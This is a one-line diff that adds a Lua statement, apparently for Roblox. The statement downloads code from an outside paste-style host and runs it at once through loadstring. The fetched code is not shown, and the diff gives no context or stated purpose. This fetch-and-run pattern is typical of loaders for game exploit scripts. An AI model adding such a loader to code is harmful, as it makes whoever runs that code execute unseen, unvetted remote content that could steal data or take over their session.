@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/4SIJ9Bf7V1D9VQ1p/raw", true))()
